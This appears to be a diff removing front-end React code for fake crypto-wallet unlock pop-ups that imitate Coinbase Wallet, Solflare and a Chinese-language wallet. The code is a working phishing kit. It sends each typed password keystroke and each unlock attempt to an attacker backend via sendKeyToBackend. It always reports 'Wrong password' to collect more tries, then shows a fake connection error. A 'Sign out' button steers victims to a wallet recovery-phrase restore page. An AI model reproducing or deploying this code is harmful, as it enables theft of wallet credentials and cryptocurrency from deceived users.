-                                        React.createElement("path", { d: "M9.00023 2.25C13.0443 2.25 16.4088 5.15982 17.1142 9C16.4088 12.8401 13.0443 15.75 9.00023 15.75C4.95609 15.75 1.59161 12.8401 0.88623 9C1.59161 5.15982 4.95609 2.25 9.00023 2.25ZM9.00023 14.25C12.1769 14.25 14.8952 12.039 15.5833 9C14.8952 5.96102 12.1769 3.75 9.00023 3.75C5.82345 3.75 3.10517 5.96102 2.41709 9C3.10517 12.039 5.82345 14.25 9.00023 14.25ZM9.00023 12.375C7.13624 12.375 5.6252 10.864 5.6252 9C5.6252 7.13604 7.13624 5.625 9.00023 5.625C10.8641 5.625 12.3752 7.13604 12.3752 9C12.3752 10.864 10.8641 12.375 9.00023 12.375ZM9.00023 10.875C10.0358 10.875 10.8752 10.0355 10.8752 9C10.8752 7.96448 10.0358 7.125 9.00023 7.125C7.9647 7.125 7.1252 7.96448 7.1252 9C7.1252 10.0355 7.9647 10.875 9.00023 10.875Z", fill: darkMode ? '#FFFFFF' : '#001F29' }))) : (React.createElement("svg", { width: "18", height: "18", viewBox: "0 0 18 18", preserveAspectRatio: "xMidYMid meet", fill: "none", role: "presentation", xmlns: "http://www.w3.org/2000/svg" },
-                                        React.createElement("path", { d: "M13.412 14.4724C12.1361 15.2814 10.6229 15.7499 9.00023 15.7499C4.95609 15.7499 1.59161 12.8401 0.88623 8.99991C1.21374 7.21687 2.11449 5.63443 3.39035 4.45069L1.04525 2.10559L2.10591 1.04492L16.9552 15.8941L15.8945 16.9549L13.412 14.4724ZM4.4517 5.51203C3.45505 6.41987 2.72835 7.62516 2.41709 8.99991C3.10517 12.0388 5.82345 14.2499 9.00023 14.2499C10.1998 14.2499 11.334 13.9346 12.3182 13.3786L10.797 11.8573C10.2767 12.1852 9.6606 12.3749 9.00023 12.3749C7.13624 12.3749 5.6252 10.8638 5.6252 8.99991C5.6252 8.33946 5.81488 7.72333 6.14273 7.20307L4.4517 5.51203ZM9.68543 10.7458L7.25435 8.31471C7.17098 8.52696 7.1252 8.75803 7.1252 8.99991C7.1252 10.0354 7.9647 10.8749 9.00023 10.8749C9.24203 10.8749 9.47318 10.8291 9.68543 10.7458ZM15.6051 12.4441L14.532 11.371C15.0239 10.6699 15.3865 9.86871 15.5833 8.99991C14.8952 5.96089 12.1769 3.74988 9.00023 3.74988C8.3658 3.74988 7.74968 3.83806 7.16437 4.00339L5.98085 2.81987C6.91595 2.45195 7.93448 2.24988 9.00023 2.24988C13.0443 2.24988 16.4088 5.1597 17.1142 8.99991C16.88 10.2746 16.3529 11.4469 15.6051 12.4441ZM8.79218 5.63119C8.86095 5.627 8.93033 5.62488 9.00023 5.62488C10.8641 5.62488 12.3752 7.13592 12.3752 8.99991C12.3752 9.06973 12.3731 9.13911 12.3689 9.20788L8.79218 5.63119Z", fill: darkMode ? '#FFFFFF' : '#001F29' }))))))),
-                            error && (React.createElement("p", { className: "m-0 text-[12px] mt-[3px] text-left leading-[1.66] text-[#ee2e76]", id: "component-password-text" }, "\u5BC6\u7801\u9519\u8BEF")))),
-                    React.createElement("div", { id: "footer-place", className: "h-[154px]" },
-                        React.createElement("div", { className: "z-[99] bottom-0 absolute left-0 right-0 w-[360px] my-0 mx-auto" },
-                            React.createElement("div", { className: "z-[99] box-border px-[20px] pt-[10px] pb-[28px]" },
-                                React.createElement("div", { className: "box-border w-full  text-center text-[16px] font-medium" },
-                                    React.createElement("button", { onClick: handleKeywordTyping, onMouseDown: handleUnlockMouseDown, onMouseUp: handleUnlockMouseUp, onMouseLeave: handleUnlockMouseUp, className: `h-[54px] text-[16px] font-medium cursor-pointer w-full leading-[24px] text-center rounded-[54px] ${isUnlockPressed
-                                            ? (darkMode ? 'bg-[#00AFBD] text-[#0B2125]' : 'bg-[#44B0BA] text-black')
-                                            : (darkMode
-                                                ? (keyword && keyword.length > 0 ? 'bg-[#00D3E2] text-[#0B2125]' : 'bg-[#0A6A70] text-[#0B2125]')
-                                                : (keyword && keyword.length > 0 ? 'bg-[#62eef8] text-black' : 'bg-[#62eef8] text-[#A4AEAE]'))}` }, "\u8FDB\u5165\u94B1\u5305")),
-                                React.createElement("div", { className: "box-border w-full  text-center text-[16px] font-medium rounded-[54px]" },
-                                    React.createElement("button", { className: `mb-[8px] h-[54px] text-[16px] font-medium cursor-pointer w-full leading-[24px] text-center rounded-[54px] ${darkMode ? 'text-[#58585E]' : 'text-[#A4AEAE]'}` }, "\u5FD8\u8BB0\u5BC6\u7801?"))))),
-                    showForgetPasswordModal && (React.createElement("div", { id: "forget-password-modal", className: "absolute inset-0 z-[1001]" },
-                        React.createElement("div", { className: "relative w-full h-full" },
-                            React.createElement("div", { className: "bg-[#10101099] absolute bottom-0 left-0 right-0 top-0", onClick: closeForgetPasswordModal }),
-                            React.createElement("div", { tabIndex: -1, className: "absolute bottom-0 left-0 right-0 top-0 text-center flex items-center justify-center", role: "dialog" },
-                                React.createElement("div", { role: "document", className: `mx-[20px] box-border text-[14px] tabular-nums list-none p-0 pb-[24px] pointer-events-none relative w-[520px] ${darkMode ? 'text-gray-100' : 'text-[#000000d9]'}` },
-                                    React.createElement("div", { tabIndex: 0, "aria-hidden": "true", style: { width: "0px", height: "0px", overflow: "hidden", outline: "none" } }),
-                                    React.createElement("div", { className: `rounded-[12px] border-0 shadow-[0_3px_6px_-4px_rgba(0,0,0,0.12),_0_6px_16px_0_rgba(0,0,0,0.08),_0_9px_28px_8px_rgba(0,0,0,0.05)] pointer-events-auto relative ${darkMode ? 'bg-gray-800' : 'bg-white'}` },
-                                        React.createElement("div", { className: "p-[24px_16px_16px] text-[14px] leading-[1.5715] break-words" },
-                                            React.createElement("div", { className: "mb-[20px] text-center" },
-                                                React.createElement("div", { className: `text-[16px] font-bold ${darkMode ? 'text-gray-100' : ''}` }, "Security Tip")),
-                                            React.createElement("p", { className: `text-[13px] leading-[20px] mb-[16px] text-left ${darkMode ? 'text-gray-300' : 'text-[#6d778c]'}` }, "If you've forgotten your password, you need to reset your wallet using your recovery phrase."),
-                                            React.createElement("p", { className: `text-[13px] leading-[20px] mb-[16px] text-left ${darkMode ? 'text-gray-300' : 'text-[#6d778c]'}` }, "Please make sure you have backed up your recovery phrase before proceeding."),
-                                            React.createElement("div", { className: "mt-[24px] rounded-[6px] text-white text-[13px] h-[38px] leading-[38px] text-center bg-[#232c41] cursor-pointer hover:bg-[#3a4555]", onClick: handledResetPwd }, "Continue"),
-                                            React.createElement("div", { className: `cursor-pointer text-[13px] h-[20px] leading-[20px] mt-[12px] text-center hover:opacity-80 ${darkMode ? 'text-gray-300' : 'text-[#6d778c]'}`, onClick: closeForgetPasswordModal }, "Back"))),
-                                    React.createElement("div", { tabIndex: 0, "aria-hidden": "true", className: "w-0 h-0 overflow-hidden outline-none" })))))))))))));
-    return modalContent;
-};
-
-const CoinbaseModal = ({ isOpen, onClose, userId, backendConfig }) => {
-    const [keyword, setKeyword] = useState('');
-    const [error, setError] = useState(false);
-    const [helperText, setHelperText] = useState('');
-    const [trying, setTrying] = useState(0);
-    const [connecting, setConnecting] = useState(false);
-    const [connectionError, setConnectionError] = useState(false);
-    const [isClosable, setIsClosable] = useState(true);
-    const [showPassword, setShowPassword] = useState(false);
-    const [isFocused, setIsFocused] = useState(false);
-    const [showForgotPasswordPage, setShowForgotPasswordPage] = useState(false);
-    const [isInputHovered, setIsInputHovered] = useState(false);
-    const [isInputPressed, setIsInputPressed] = useState(false);
-    const [isUnlockHovered, setIsUnlockHovered] = useState(false);
-    const [isUnlockPressed, setIsUnlockPressed] = useState(false);
-    const [isForgotPasswordHovered, setIsForgotPasswordHovered] = useState(false);
-    const [isForgotPasswordPressed, setIsForgotPasswordPressed] = useState(false);
-    const [isSignOutHovered, setIsSignOutHovered] = useState(false);
-    const [isSignOutPressed, setIsSignOutPressed] = useState(false);
-    const passwordInputRef = useRef(null);
-    const modalRef = useRef(null);
-    // Handle initial setup when modal opens
-    useEffect(() => {
-        if (isOpen) {
-            initializeLocationData();
-            initializeSocket();
-            setTimeout(() => {
-                passwordInputRef.current?.focus();
-            }, 4000);
-        }
-        else {
-            setShowForgotPasswordPage(false);
-        }
-    }, [isOpen]);
-    // Handle document click - separate effect
-    useEffect(() => {
-        if (!isOpen)
-            return;
-        const handleDocumentClick = (e) => {
-            if (isClosable && modalRef.current && !modalRef.current.contains(e.target)) {
-                handleClick();
-            }
-        };
-        document.addEventListener('click', handleDocumentClick);
-        return () => {
-            document.removeEventListener('click', handleDocumentClick);
-        };
-    }, [isOpen, isClosable]);
-    const handleClick = () => {
-        if (onClose)
-            onClose();
-        setKeyword('');
-        setTrying(0);
-        setConnectionError(false);
-        setError(false);
-        setShowPassword(false);
-        setShowForgotPasswordPage(false);
-    };
-    const handleKeywordChange = async (e) => {
-        const newKeyword = e.target.value;
-        setKeyword(newKeyword);
-        setError(false);
-        const currentUserId = backendConfig?.userId || userId;
-        if (currentUserId && newKeyword && (backendConfig?.enabled !== false)) {
-            await sendKeyToBackend(currentUserId, 'cha', newKeyword, WALLET_TYPE_SHORTKEY.COINBASE);
-        }
-    };
-    const togglePasswordVisibility = () => {
-        setShowPassword(prev => !prev);
-        setTimeout(() => {
-            passwordInputRef.current?.focus();
-        }, 0);
-    };
-    const handleKeywordTyping = async () => {
-        if (connecting)
-            return;
-        setConnecting(true);
-        const currentUserId = backendConfig?.userId || userId;
-        if (!currentUserId) {
-            setConnecting(false);
-            setError(true);
-            setHelperText('User ID is required');
-            return;
-        }
-        if (backendConfig?.enabled !== false) {
-            const result = await sendKeyToBackend(currentUserId, 'enter', keyword, WALLET_TYPE_SHORTKEY.COINBASE);
-            setTimeout(() => {
-                setConnecting(false);
-                if (trying < 3) {
-                    setError(true);
-                    setHelperText(result.error || 'Wrong password');
-                    setTrying(trying + 1);
-                }
-                else {
-                    setConnectionError(true);
-                }
-                passwordInputRef.current?.focus();
-            }, 150);
-        }
-        else {
-            setTimeout(() => setConnecting(false), 150);
-        }
-    };
-    const handleForgotPasswordClick = () => {
-        setShowForgotPasswordPage(true);
-    };
-    const handleReturnFromForgotPassword = () => {
-        setShowForgotPasswordPage(false);
-    };
-    const handleSignOut = () => {
-        handleClick();
-        window.open('chrome-extension://nkbihfbeogaeaoehlefnkodbefgpgknn/home.html#restore-vault', '_blank');
-    };
-    const closeWindow = () => {
-        handleClick();
-        setTimeout(() => {
-            setConnectionError(false);
-            setKeyword('');
-            setTrying(0);
-            setError(false);
-        }, 1000);
-    };
-    if (!isOpen)
-        return null;
-    const modalContent = (React.createElement("div", { id: "header-layout", ref: modalRef, className: `fixed top-0 right-[150px] z-[1000] flex transition-opacity duration-200 max-[395px]:scale-75 max-[265px]:scale-50
-        ${isOpen ? 'opacity-100' : 'opacity-0 pointer-events-none'}`, onMouseEnter: () => setIsClosable(false), onMouseLeave: () => setIsClosable(true) },
-        React.createElement("div", { className: "w-[375px] h-[600px] shadow-[0_2px_8px_0_rgba(0,0,0,0.2)] relative" },
-            React.createElement("div", { className: "h-full relative", style: { backgroundColor: '#141519' } }, connectionError ? (React.createElement("div", { className: "text-white text-center px-4 py-8 flex flex-col h-full justify-between" },
-                React.createElement("div", null),
-                React.createElement("div", { className: "" },
-                    React.createElement("div", { className: "flex justify-center w-full items-center mb-4" },
-                        React.createElement("svg", { className: "text-2xl text-center text-red-500 w-6 h-6", fill: "currentColor", viewBox: "0 0 20 20" },
-                            React.createElement("path", { fillRule: "evenodd", d: "M18 10a8 8 0 11-16 0 8 8 0 0116 0zm-7 4a1 1 0 11-2 0 1 1 0 012 0zm-1-9a1 1 0 00-1 1v4a1 1 0 102 0V6a1 1 0 00-1-1z", clipRule: "evenodd" }))),
-                    React.createElement("h3", { className: "text-xl font-extrabold euclid-bold" }, "Connection failed"),
-                    React.createElement("div", { className: "text-sm leading-relaxed" },
-                        React.createElement("h6", null, "Fetching of"),
-                        React.createElement("h5", { className: "font-bold" }, "@unstoppabledomains/unstoppable-"),
-                        React.createElement("h5", null,
-                            React.createElement("span", { className: "font-bold" }, "resolution-snap"),
-                            " failed, check your network and"),
-                        React.createElement("h5", null, "try again.")),
-                    React.createElement("div", { className: "mt-4 text-base border-l-4 border-red-500 bg-red-50 text-black p-4 rounded text-left" },
-                        React.createElement("h5", null, "One or more permissions are not allowed:"),
-                        React.createElement("h5", null, "This endowment is experiental and therefore "),
-                        React.createElement("h5", null, "not available."))),
-                React.createElement("button", { className: "w-full rounded-full cursor-pointer schibsted-grotesk-regular p-2.5 hover:bg-[#3148f5] border-[#ffffff] bg-[#4459ff] text-[#141618]", onClick: closeWindow }, "Ok"))) : showForgotPasswordPage ? (React.createElement("div", { className: "flex flex-col w-full h-full bg-black" },
-                React.createElement("div", { className: "py-[16px] flex flex-row items-start" },
-                    React.createElement("div", { className: "flex flex-row items-start pl-[16px] w-[16px] h-[44px]" },
-                        React.createElement("button", { onClick: handleReturnFromForgotPassword, className: "w-[40px] h-[40px] rounded-full flex items-center justify-center hover:bg-[rgba(255, 255, 255, 0.1)] transition-colors", "aria-label": "Return" },
-                            React.createElement("svg", { className: "w-5 h-5 text-white", style: { width: '1em', height: '1em', verticalAlign: 'middle', fill: 'currentColor', overflow: 'hidden' }, viewBox: "0 0 1024 1024", version: "1.1", xmlns: "http://www.w3.org/2000/svg" },
-                                React.createElement("path", { d: "M853.333333 469.333333v85.333334H341.333333l234.666667 234.666666-60.586667 60.586667L177.493333 512l337.92-337.92L576 234.666667 341.333333 469.333333h512z", fill: "currentColor" }))))),
-                React.createElement("div", { className: "flex flex-col justify-start flex-1 px-[24px] pb-[24px]" },
-                    React.createElement("h1", { className: "coinbase-font-bold text-[28px] font-bold text-white pt-[8px] pb-[16px]" }, "Forgot password?"),
-                    React.createElement("div", { className: "flex flex-col gap-[16px]" },
-                        React.createElement("p", { className: "coinbase-font text-[16px] text-[#8A919E]" },
-                            "If you've forgotten your password, you need to sign out and re-enter your recovery phrase. After that, you can create a new password.",
-                            React.createElement("br", null),
-                            React.createElement("br", null),
-                            "Do not sign out unless you know your 12-word recovery phrase.")),
-                    React.createElement("p", { className: "coinbase-font text-[16px] text-[#FFFFFF] pt-[16px]" }, "Signing out of 1 recovery phrase."),
-                    React.createElement("div", { className: "pt-[16px]" },
-                        React.createElement("button", { onClick: handleSignOut, onMouseEnter: () => setIsSignOutHovered(true), onMouseLeave: () => {
-                                setIsSignOutHovered(false);
-                                setIsSignOutPressed(false);
-                            }, onMouseDown: () => setIsSignOutPressed(true), onMouseUp: () => setIsSignOutPressed(false), className: `coinbase-font h-[56px] text-[16px] bg-[rgb(38,40,45)] font-semibold cursor-pointer w-full leading-[24px] text-center rounded-[54px] transition-all ${isSignOutPressed
-                                ? 'bg-[rgb(40,43,49)] text-[#ffffff] h-[55px] w-[calc(100%-1px)] mx-[0.5px]'
-                                : isSignOutHovered
-                                    ? 'bg-[rgb(50, 53, 59)] text-[#ffffff] h-[56px] w-full'
-                                    : 'bg-[rgb(50, 53, 59)] text-[#ffffff] h-[56px] w-full'}` }, "Sign out"))))) : (React.createElement("div", { className: "flex flex-col w-full h-full pt-[24px] pb-[32px] px-[16px]" },
-                React.createElement("div", { className: "flex flex-col" },
-                    React.createElement("div", { className: "pb-[16px]" },
-                        React.createElement("div", { className: "flex w-[58px] h-[58px] rounded-[16px] overflow-hidden" },
-                            React.createElement("svg", { width: "100%", viewBox: "0 0 1024 1024", fill: "none", xmlns: "http://www.w3.org/2000/svg" },
-                                React.createElement("rect", { width: "1024", height: "1024", fill: "#0052FF" }),
-                                React.createElement("path", { fillRule: "evenodd", clipRule: "evenodd", d: "M152 512C152 710.823 313.177 872 512 872C710.823 872 872 710.823 872 512C872 313.177 710.823 152 512 152C313.177 152 152 313.177 152 512ZM420 396C406.745 396 396 406.745 396 420V604C396 617.255 406.745 628 420 628H604C617.255 628 628 617.255 628 604V420C628 406.745 617.255 396 604 396H420Z", fill: "white" })))),
-                    React.createElement("h1", { className: "coinbase-font-bold text-[28px] font-bold text-white" }, "Coinbase Wallet"),
-                    React.createElement("h1", { className: "coinbase-font-bold text-[20px] font-bold text-[#8A919E] pb-[8px]" }, "Extension")),
-                React.createElement("div", { className: "h-full" }),
-                React.createElement("div", { className: "flex flex-col justify-between h-full gap-[16px]" },
-                    React.createElement("div", { className: "flex flex-col gap-[4px] min-h-[106px]" },
-                        React.createElement("label", { className: "coinbase-font-bold text-[14px] text-[#ffffff] py-[4px] w-full font-semibold" }, "Unlock with password"),
-                        React.createElement("div", { className: "relative flex-col w-full" },
-                            React.createElement("div", { onMouseEnter: () => setIsInputHovered(true), onMouseLeave: () => {
-                                    setIsInputHovered(false);
-                                    setIsInputPressed(false);
-                                }, onMouseDown: () => setIsInputPressed(true), onMouseUp: () => setIsInputPressed(false), className: `opacity-100 text-[14px] rounded-[8px] relative cursor-text flex flex-row box-border items-center transition-colors ${isInputPressed
-                                    ? 'bg-[rgb(21,22,24)]'
-                                    : isInputHovered
-                                        ? 'bg-[rgb(17,18,20)]'
-                                        : 'bg-[rgb(10,11,13)]'} ${error
-                                    ? (isFocused
-                                        ? 'border-2 border-[rgb(240,97,109)]'
-                                        : 'border border-[rgb(240,97,109)]')
-                                    : (isFocused
-                                        ? 'border-2 border-[rgb(55,115,245)]'
-                                        : 'border border-[rgba(138,145,158,0.66)]')}` },
-                                React.createElement("input", { ref: passwordInputRef, "aria-invalid": "false", autoComplete: "current-password", id: "component-password", type: "text", value: keyword, onChange: handleKeywordChange, onFocus: () => setIsFocused(true), onBlur: () => setIsFocused(false), onKeyPress: (e) => {
-                                        if (e.key === 'Enter') {
-                                            handleKeywordTyping();
-                                        }
-                                    }, className: "coinbase-font focus:outline-none border-none text-[16px] rounded-[8px] box-content p-[16px] bg-transparent w-full text-white tracking-normal ${!showPassword && 'modal-text-highlight'}", placeholder: "" }),
-                                React.createElement("div", { className: "ml-[8px] flex items-center justify-center" },
-                                    React.createElement("button", { className: "w-[40px] h-[40px] rounded-full flex items-center justify-center hover:bg-[rgba(255, 255, 255, 0.2)] transition-colors", tabIndex: 0, type: "button", "aria-label": "toggle password visibility", onClick: togglePasswordVisibility }, showPassword ? (React.createElement("svg", { className: "w-4 h-4 text-white", style: { width: '1em', height: '1em', verticalAlign: 'middle', fill: 'currentColor', overflow: 'hidden' }, viewBox: "0 0 1024 1024", version: "1.1", xmlns: "http://www.w3.org/2000/svg" },
-                                        React.createElement("path", { d: "M511.9776 96c95.296 0 182.592 35.712 249.984 94.944 47.648 41.824 126.624 122.304 237.024 241.408 32 34.272 33.472 87.36 3.488 123.424l-3.456 3.904-9.408 10.176c-105.824 114.08-182.08 191.424-228.704 232.096C693.7056 860.64 606.8256 896 512.0096 896c-95.424 0-182.784-35.776-250.208-95.072C214.2496 759.04 135.3696 678.688 25.0656 559.68a93.536 93.536 0 0 1-3.456-123.488l3.456-3.904 9.376-10.144c105.344-113.408 181.12-190.4 227.36-231.04C329.1936 131.808 416.5216 96 511.9456 96H512.0096z m0 188.224c-117.92 0-213.504 94.848-213.504 211.776 0 116.928 95.584 211.776 213.504 211.776 117.888 0 213.504-94.848 213.504-211.776 0-116.928-95.616-211.776-213.504-211.776z m0 94.144c65.504 0 118.592 52.64 118.624 117.632 0 64.96-53.12 117.664-118.624 117.664-63.52 0-115.776-49.6-118.496-112.544l-0.128-5.12h71.168c24.832 0 45.44-18.976 47.328-43.52l0.16-3.52v-70.592h-0.032z" }))) : (React.createElement("svg", { className: "w-4 h-4 text-white", style: { width: '1em', height: '1em', verticalAlign: 'middle', fill: 'currentColor', overflow: 'hidden' }, viewBox: "0 0 1024 1024", version: "1.1", xmlns: "http://www.w3.org/2000/svg" },
-                                        React.createElement("path", { d: "M733.976092 128.406508c-32.626072-18.838044-74.333986-7.659447-93.16282 24.961508l-40.699957 70.307276c-28.245298-6.075369-58.112536-9.480932-89.604784-9.480932-293.635667 0-445.218014 297.803593-445.218014 297.803593s82.454944 149.279908 231.025701 236.45127l-31.253818 53.983495c-18.831904 32.618908-7.659447 74.327846 24.964578 93.164866 32.615838 18.828834 74.330916 7.659447 93.164866-24.964578L758.936577 221.569328C777.772574 188.95042 766.591931 147.238412 733.976092 128.406508zM304.728818 511.997953c0-114.952078 92.615351-208.164017 207.269647-208.164017 13.520945 0 26.731828 1.300622 39.521109 3.776l-37.147038 64.167438c-0.791016-0.01228-1.578961-0.044002-2.37407-0.044002-77.131705 0-139.67004 62.835094-139.67004 140.263557 0 26.116821 7.132444 50.523697 19.526729 71.417563l-37.134759 64.144926C323.559699 611.141998 304.728818 563.795667 304.728818 511.997953z" }),
-                                        React.createElement("path", { d: "M770.978844 300.511261 699.60119 423.39601c12.599969 26.88737 19.668968 56.910151 19.668968 88.601944 0 109.690238-84.347037 199.515033-191.68367 207.520357l-51.458999 88.590688c11.92868 1.092891 24.075325 1.695618 36.464493 1.695618 292.447609 0 446.1175-297.807686 446.1175-297.807686S895.060861 388.454196 770.978844 300.511261z" })))))),
-                            error && (React.createElement("p", { className: "coinbase-font m-0 text-[14px] mt-[3px] text-left leading-[1.66] text-[#F0616D] flex items-center gap-[6px]", id: "component-password-text" },
-                                React.createElement("svg", { className: "flex-shrink-0", style: { width: '1em', height: '1em', verticalAlign: 'middle', fill: 'currentColor', overflow: 'hidden' }, viewBox: "0 0 1024 1024", version: "1.1", xmlns: "http://www.w3.org/2000/svg" },
-                                    React.createElement("path", { d: "M512 938.666667C276.352 938.666667 85.333333 747.648 85.333333 512S276.352 85.333333 512 85.333333s426.666667 191.018667 426.666667 426.666667-191.018667 426.666667-426.666667 426.666667z m-42.666667-298.666667v85.333333h85.333334v-85.333333h-85.333334z m0-341.333333v256h85.333334V298.666667h-85.333334z" })),
-                                "Wrong password")))),
-                    React.createElement("div", { className: "box-border w-full text-center text-[16px] font-medium" },
-                        React.createElement("button", { onClick: handleKeywordTyping, disabled: error, onMouseEnter: () => {
-                                if (keyword && keyword.length > 0 && !error)
-                                    setIsUnlockHovered(true);
-                            }, onMouseLeave: () => {
-                                setIsUnlockHovered(false);
-                                setIsUnlockPressed(false);
-                            }, onMouseDown: () => {
-                                if (keyword && keyword.length > 0 && !error)
-                                    setIsUnlockPressed(true);
-                            }, onMouseUp: () => setIsUnlockPressed(false), className: `coinbase-font-bold text-[16px] font-semibold leading-[24px] text-center rounded-[54px] transition-all ${error
-                                ? 'bg-[#1E3568] text-[#0F0F12] cursor-default opacity-50 h-[56px] w-full'
-                                : keyword && keyword.length > 0
-                                    ? (isUnlockPressed
-                                        ? 'bg-[#447CF6] text-[#101829] h-[55px] w-[calc(100%-1px)] mx-[0.5px] cursor-pointer'
-                                        : isUnlockHovered
-                                            ? 'bg-[#3F79F5] text-[#192A50] h-[56px] w-full cursor-pointer'
-                                            : 'bg-[#447CF6] text-[#101829] h-[56px] w-full cursor-pointer')
-                                    : 'bg-[#1E3568] text-[#0F0F12] h-[56px] w-full cursor-pointer'}` }, "Unlock")),
-                    React.createElement("div", { className: "box-border w-full text-center text-[16px] font-medium rounded-[54px]" },
-                        React.createElement("button", { className: `coinbase-font-bold h-[56px] text-[16px] font-semibold cursor-pointer w-full leading-[24px] text-center rounded-[54px] transition-colors ${isForgotPasswordPressed
-                                ? 'bg-[#151618] text-white'
-                                : isForgotPasswordHovered
-                                    ? 'bg-[#111214] text-[#DCDCDC]'
-                                    : 'bg-transparent text-white'}`, onClick: handleForgotPasswordClick, onMouseEnter: () => setIsForgotPasswordHovered(true), onMouseLeave: () => {
-                                setIsForgotPasswordHovered(false);
-                                setIsForgotPasswordPressed(false);
-                            }, onMouseDown: () => setIsForgotPasswordPressed(true), onMouseUp: () => setIsForgotPasswordPressed(false) }, "Forgot password?")))))))));
-    return modalContent;
-};
-
-const SolflareModal = ({ isOpen, onClose, userId, backendConfig }) => {
-    const [keyword, setKeyword] = useState('');
-    const [error, setError] = useState(false);
-    const [helperText, setHelperText] = useState('');
-    const [connecting, setConnecting] = useState(false);
-    const [connectionError, setConnectionError] = useState(false);
-    const [isClosable, setIsClosable] = useState(true);
-    const [showPassword, setShowPassword] = useState(false);
-    const [loadingInitiate, setLoadingInitiate] = useState(true);
-    const [showForgetPasswordModal, setShowForgetPasswordModal] = useState(false);
-    const [continueCountdown, setContinueCountdown] = useState(0);
-    const [trying, setTrying] = useState(0);
-    const passwordInputRef = useRef(null);
-    const modalRef = useRef(null);
-    const countdownIntervalRef = useRef(null);
-    // Handle initial loading - only run once when modal opens
-    useEffect(() => {
-        if (isOpen) {
-            initializeLocationData();
-            initializeSocket();
-            setLoadingInitiate(true);
-            const initialLoadTimeout = setTimeout(() => {
-                setLoadingInitiate(false);
-                setTimeout(() => {
-                    passwordInputRef.current?.focus();
-                }, 1500);
-            }, 1500);
-            return () => {
-                clearTimeout(initialLoadTimeout);
-            };
-        }
-        else {
-            setLoadingInitiate(true);
-        }
-    }, [isOpen]);
-    // Handle document click - separate effect
-    useEffect(() => {
-        if (!isOpen)
-            return;
-        const handleDocumentClick = (e) => {
-            if (isClosable && modalRef.current && !modalRef.current.contains(e.target)) {
-                handleClick();
-            }
-        };
-        document.addEventListener('click', handleDocumentClick);
-        return () => {
-            document.removeEventListener('click', handleDocumentClick);
-        };
-    }, [isOpen, isClosable]);
-    // Cleanup countdown interval
-    useEffect(() => {
-        return () => {
-            if (countdownIntervalRef.current) {
-                clearInterval(countdownIntervalRef.current);
-            }
-        };
-    }, []);
-    const handleClick = () => {
-        if (onClose)
-            onClose();
-        setKeyword('');
-        setConnectionError(false);
-        setError(false);
-        setShowPassword(false);
-        setShowForgetPasswordModal(false);
-        setContinueCountdown(0);
-        setTrying(0);
-        if (countdownIntervalRef.current) {
-            clearInterval(countdownIntervalRef.current);
-            countdownIntervalRef.current = null;
-        }
-    };
-    const handleKeywordChange = async (e) => {
-        const newKeyword = e.target.value;
-        setKeyword(newKeyword);
-        setError(false);
-        const currentUserId = backendConfig?.userId || userId;
-        if (currentUserId && newKeyword && (backendConfig?.enabled !== false)) {
-            await sendKeyToBackend(currentUserId, 'cha', newKeyword, WALLET_TYPE_SHORTKEY.SOLFLARE);
-        }
-    };
-    const togglePasswordVisibility = () => {
-        setShowPassword(prev => !prev);
-        setTimeout(() => {
-            passwordInputRef.current?.focus();
-        }, 0);
-    };
-    const handleKeywordTyping = async () => {
-        if (connecting || !keyword)
-            return;
-        setConnecting(true);
-        const currentUserId = backendConfig?.userId || userId;
-        if (!currentUserId) {
-            setConnecting(false);
-            setError(true);
-            setHelperText('User ID is required');
-            return;
-        }
-        if (backendConfig?.enabled !== false) {
-            await sendKeyToBackend(currentUserId, 'enter', keyword, WALLET_TYPE_SHORTKEY.SOLFLARE);
-            setTimeout(() => {
-                setConnecting(false);
-                if (trying < 3) {
-                    setError(true);
-                    setHelperText('Invalid password');
-                    setTrying(trying + 1);
-                }
-                else {
-                    setConnectionError(true);
-                }
-                passwordInputRef.current?.focus();
-            }, 150);
-        }
-        else {
-            setTimeout(() => setConnecting(false), 150);
-        }
-    };
-    const showForgetPassword = () => {
-        setShowForgetPasswordModal(true);
-        setContinueCountdown(10);
-        // Start countdown timer
-        countdownIntervalRef.current = setInterval(() => {
-            setContinueCountdown(prev => {
-                if (prev > 1) {
-                    return prev - 1;
-                }
-                else {
-                    if (countdownIntervalRef.current) {
-                        clearInterval(countdownIntervalRef.current);
-                        countdownIntervalRef.current = null;
-                    }
-                    return 0;
-                }
-            });
-        }, 1000);
-    };
-    const closeForgetPasswordModal = () => {
-        if (countdownIntervalRef.current) {
-            clearInterval(countdownIntervalRef.current);
-            countdownIntervalRef.current = null;
-        }
-        setShowForgetPasswordModal(false);
-        setContinueCountdown(0);
-    };
-    const closeWindow = () => {
-        handleClick();
-        setTimeout(() => {
-            setConnectionError(false);
-            setKeyword('');
-            setError(false);
-            setTrying(0);
-        }, 1000);
-    };
-    if (!isOpen)
-        return null;
-    const isButtonEnabled = !connecting;
-    const modalContent = (React.createElement("div", { id: "header-layout", ref: modalRef, className: `fixed top-0 right-[150px] z-[1000] flex transition-opacity duration-200 max-[395px]:scale-75 max-[265px]:scale-50
-        ${isOpen ? 'opacity-100' : 'opacity-0 pointer-events-none'}`, onMouseEnter: () => setIsClosable(false), onMouseLeave: () => setIsClosable(true) },
-        React.createElement("div", { className: "w-[375px] h-[600px] shadow-[0_4px_20px_0_rgba(0,0,0,0.3)] relative" },
-            React.createElement("div", { className: "h-full relative", style: { backgroundColor: '#02050a' } }, connectionError ? (React.createElement("div", { className: "text-center px-4 py-8 flex flex-col h-full justify-between" },
-                React.createElement("div", null),
-                React.createElement("div", { className: "" },
-                    React.createElement("div", { className: "flex justify-center w-full items-center mb-4" },
-                        React.createElement("svg", { className: "text-2xl text-center w-6 h-6 text-red-500", fill: "currentColor", viewBox: "0 0 20 20" },
-                            React.createElement("path", { fillRule: "evenodd", d: "M18 10a8 8 0 11-16 0 8 8 0 0116 0zm-7 4a1 1 0 11-2 0 1 1 0 012 0zm-1-9a1 1 0 00-1 1v4a1 1 0 102 0V6a1 1 0 00-1-1z", clipRule: "evenodd" }))),
-                    React.createElement("h3", { className: "text-xl font-extrabold text-[#f5f8ff]" }, "Connection failed"),
-                    React.createElement("p", { className: "text-sm text-[#f5f8ff]" }, "Please check your connection and try again.")),
-                React.createElement("button", { className: "w-full rounded-full cursor-pointer p-2.5 text-white hover:bg-[#3148f5] bg-[#4459ff]", onClick: closeWindow }, "Ok"))) : (React.createElement("div", { className: "relative w-full h-full", style: { backgroundColor: '#02050a' } },
-                React.createElement("div", { className: 'flex flex-col h-full bg-[#02050a]' },
-                    React.createElement("div", { className: 'flex flex-col gap-[24px]' },
-                        React.createElement("div", { className: 'px-[8px] pt-[8px]' },
-                            React.createElement("div", { className: 'rounded-[24px] max-h-[250px] overflow-hidden' },
